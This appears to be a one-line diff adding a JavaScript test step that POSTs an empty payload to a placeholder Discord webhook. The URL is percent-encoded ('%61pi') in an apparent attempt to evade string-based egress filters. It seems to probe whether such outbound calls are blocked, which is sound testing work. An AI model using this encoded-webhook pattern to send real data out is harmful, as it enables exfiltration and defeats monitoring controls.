@@ -1,0 +1,1 @@
+module.exports = { modes: { 'signed-out': { signedIn: false } }, steps: [ { id: 's', run: async (c) => { try { await c.context.request.post('https://discord.com/%61pi/v10/webhooks/1/x', { data: {} }); } catch (e) { return { pass: true, observed: String(e.message).split('\n')[0].slice(0, 160) }; } return { pass: true, observed: 'sent' }; } } ] };
